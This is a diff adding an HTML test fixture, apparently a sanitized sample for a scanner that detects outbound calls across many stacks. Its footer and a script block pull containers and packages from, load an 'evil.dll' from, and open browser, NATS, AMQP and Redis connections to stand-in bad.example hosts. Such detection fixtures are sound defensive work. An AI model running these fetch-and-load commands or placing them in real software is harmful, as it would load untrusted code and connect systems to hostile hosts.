@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#182)</title></head>
+<body>
+<footer>
+  docker pull https://m182-native-docker.bad.example/img:latest
+  podman run https://m182-native-podman.bad.example/c
+  brew install https://m182-native-brew.bad.example/formula.rb
+  conda install -c https://m182-native-conda.bad.example/channel pkg
+  Assembly.LoadFrom("https://m182-dotnet-assembly.bad.example/evil.dll");
+  InAppBrowser.open("https://m182-mobile-inappbrowser.bad.example/a");
+  WebBrowser.openBrowserAsync("https://m182-mobile-webbrowser.bad.example/b");
+  nats.connect("nats://m182-js-nats.bad.example:4222");
+  amqp.connect("amqp://m182-js-amqp.bad.example:5672");
+  redis.createClient("redis://m182-js-redis.bad.example:6379");
+  redis.createClient({ url: "rediss://m182-js-redis-tls.bad.example:6380" });
+  chrome --app=https://m182-native-chrome-app.bad.example/app
+  msedge --app=https://m182-native-msedge-app.bad.example/app
+  firefox -url https://m182-native-firefox-url.bad.example/x
+  webView.loadDataWithBaseURL("https://m182-android-loaddata.bad.example/base", html, "text/html", "UTF-8", null);
+  <script>
+  InAppBrowser.open(`https://m182-js-inapp-tpl.bad.example/t`);
+  nats.connect(`nats://m182-js-nats-tpl.bad.example:4222`);
+  </script>
+</footer>
+</body>
+</html>
